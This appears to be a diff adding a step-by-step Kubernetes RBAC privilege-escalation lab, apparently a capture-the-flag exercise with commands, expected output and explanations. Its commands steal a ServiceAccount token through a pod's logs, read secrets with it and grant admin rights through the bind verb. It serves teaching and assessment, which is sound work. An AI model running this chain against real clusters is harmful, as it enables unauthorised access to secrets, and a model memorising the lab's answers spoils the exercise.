@@ -1,0 +1,62 @@
+[
+  {
+    "title": "Build the developer's kubeconfig (short-lived token)",
+    "cmd": "kubectl config view --minify --raw > .lab/esc-dev.kubeconfig\nkubectl --kubeconfig .lab/esc-dev.kubeconfig config set-credentials dev --token=\"$(kubectl -n esc-dev create token dev --duration=1h)\"\nkubectl --kubeconfig .lab/esc-dev.kubeconfig config set-context --current --user=dev\nkubectl --kubeconfig .lab/esc-dev.kubeconfig config unset users.kind-seclab\nkdev() { kubectl --kubeconfig \"$PWD/.lab/esc-dev.kubeconfig\" \"$@\"; }\nkdev auth whoami",
+    "see": "`Username  system:serviceaccount:esc-dev:dev`, groups `system:serviceaccounts:esc-dev`.",
+    "why": "This is what a client hands you for a test: a kubeconfig with one identity. The token expires in an hour, and the admin credentials are removed from the copy, so `kdev` really is the developer. Keep this terminal open: later steps use `kdev`."
+  },
+  {
+    "title": "What may the developer do?",
+    "cmd": "kdev auth can-i --list -n esc-ops | grep -v '^ '\nkdev -n esc-vault get secrets",
+    "see": "`pods  [create get list watch]` and `pods/log  [get]`, then `Forbidden: ... cannot list resource \"secrets\" ... in the namespace \"esc-vault\"`.",
+    "why": "`can-i --list` asks the API server what *you* may do (a SelfSubjectRulesReview), so it works with any identity. “Create pods” looks harmless next to “no Secrets”. It is not."
+  },
+  {
+    "title": "Find a more powerful identity next door",
+    "cmd": "kdev -n esc-ops get pods -o custom-columns='POD:.metadata.name,SERVICEACCOUNT:.spec.serviceAccountName,AUTOMOUNT:.spec.automountServiceAccountToken'",
+    "see": "`nightly-backup-...   ops-admin   false`",
+    "why": "The developer cannot list ServiceAccounts, but pod specs give their names away. The backup pod does not mount its token, which looks safe. That setting protects this pod only, not the ServiceAccount."
+  },
+  {
+    "title": "Assessor view: what can ops-admin do?",
+    "cmd": "kubectl auth can-i --list -n esc-vault --as=system:serviceaccount:esc-ops:ops-admin | grep -E 'Resources|secrets'\nkubectl auth can-i get secrets -A --as=system:serviceaccount:esc-ops:ops-admin",
+    "see": "`secrets  []  []  [get list]` in esc-vault, then `no` for all namespaces.",
+    "why": "This uses your admin kubeconfig (`--as` needs impersonation rights). On a real test you do both views: the attacker's (what can I reach?) and the assessor's (what is the blast radius?). The ClusterRole is bound by a RoleBinding, so it only works in esc-vault."
+  },
+  {
+    "title": "Borrow ops-admin: run a pod as it",
+    "cmd": "kdev -n esc-ops create -f - <<'EOF'\napiVersion: v1\nkind: Pod\nmetadata:\n  name: borrow-sa\nspec:\n  serviceAccountName: ops-admin\n  automountServiceAccountToken: true\n  restartPolicy: Never\n  containers:\n    - name: c\n      image: docker.io/curlimages/curl:8.17.0\n      imagePullPolicy: IfNotPresent\n      command: [\"sh\", \"-c\", \"cat /var/run/secrets/kubernetes.io/serviceaccount/token; echo; sleep 3600\"]\nEOF\nkdev -n esc-ops wait --for=condition=Ready pod/borrow-sa --timeout=60s",
+    "see": "`pod/borrow-sa created` and `pod/borrow-sa condition met`.",
+    "why": "Nothing checks that the person creating a pod may *use* the ServiceAccount it names. `automountServiceAccountToken: true` in the pod overrides `false` on the ServiceAccount. Baseline Pod Security on esc-ops does not object either: it checks privileges, not identities."
+  },
+  {
+    "title": "Read the token through the logs",
+    "cmd": "TOKEN=$(kdev -n esc-ops logs borrow-sa)\necho \"${TOKEN:0:20}...\"\nkdev --token=\"$TOKEN\" auth whoami",
+    "see": "`eyJhbGciOiJSUzI1NiIs...`, then `Username  system:serviceaccount:esc-ops:ops-admin` with `Extra: authentication.kubernetes.io/pod-name  [borrow-sa]`.",
+    "why": "The developer has no `pods/exec`, but `pods/log` is enough when you choose what the pod prints. The extra fields show the token is bound to this pod and node: useful evidence for the report."
+  },
+  {
+    "title": "Use the borrowed token: read the vault",
+    "cmd": "kdev --token=\"$TOKEN\" -n esc-vault get secrets\nkdev --token=\"$TOKEN\" -n esc-vault get secret payments-signing-key -o jsonpath='{.data.api-key}' | base64 -d; echo\nkdev --token=\"$TOKEN\" -n default get secrets",
+    "see": "`payments-signing-key   Opaque   1`, then the decoded key `CSL{...}` (submit it), then `Forbidden` in default.",
+    "why": "The chain is complete: dev → create pod → ops-admin token → Secrets. Proving where it stops (default) keeps the finding accurate."
+  },
+  {
+    "title": "Clean up and watch the token die",
+    "cmd": "kubectl -n esc-ops delete pod borrow-sa --now\nsleep 15\nkdev --token=\"$TOKEN\" auth whoami",
+    "see": "`pod \"borrow-sa\" deleted from esc-ops namespace` (a few seconds), then after the pause `error: You must be logged in to the server (Unauthorized)`.",
+    "why": "The developer cannot delete pods, so you clean up with the admin kubeconfig. `--now` skips the 30-second grace period (the pod's `sh` ignores SIGTERM, so a plain delete waits the full 30 s). A pod-bound token is rejected once its pod is gone; the API server caches a successful token check for up to about 10 seconds (the borrowed token still worked 5 s after the delete in testing), hence the `sleep`. That is also the incident response: delete the pod. A token made with `create token` has no pod and lives until it expires."
+  },
+  {
+    "title": "Hunt for the other risky grants",
+    "cmd": "kubectl get rolebindings -A -o wide | grep -E '^NAMESPACE|esc-'\nkubectl auth can-i --list -n esc-dev --as=system:serviceaccount:esc-dev:ci-bot | grep -E 'Resources|bind'\nkubectl auth can-i --list -n esc-ops --as=system:serviceaccount:esc-dev:helpdesk | grep -E 'Resources|impersonate'",
+    "see": "Four bindings (`ci-bot-role-grantor`, `dev-pod-runner`, `helpdesk-act-as-ops`, `ops-admin-secret-reader`), then `clusterroles.rbac.authorization.k8s.io  [bind]` (plus `rolebindings [create get list delete]`) for ci-bot and `serviceaccounts  [ops-admin]  [impersonate]` for helpdesk.",
+    "why": "`-o wide` adds the subjects, so one command maps who holds what. Then grep each identity's `--list` for the escalation verbs: bind, escalate, impersonate, `serviceaccounts/token`, `nodes/proxy`, CSR approval, pod creation."
+  },
+  {
+    "title": "Demo: the bind verb",
+    "cmd": "kubectl auth can-i get secrets -n esc-dev --as=system:serviceaccount:esc-dev:ci-bot\nkubectl -n esc-dev create rolebinding ci-bot-admin --clusterrole=admin --serviceaccount=esc-dev:ci-bot --as=system:serviceaccount:esc-dev:ci-bot\nkubectl auth can-i get secrets -n esc-dev --as=system:serviceaccount:esc-dev:ci-bot\nkubectl -n esc-dev delete rolebinding ci-bot-admin",
+    "see": "`no`, `rolebinding.rbac.authorization.k8s.io/ci-bot-admin created`, `yes`, then the binding is deleted.",
+    "why": "Normally Kubernetes refuses a binding that grants more than you hold (“attempting to grant RBAC permissions not currently held”). `bind` on ClusterRoles switches that check off, so ci-bot made itself admin of esc-dev. The last line puts the lab back to its starting state."
+  }
+]
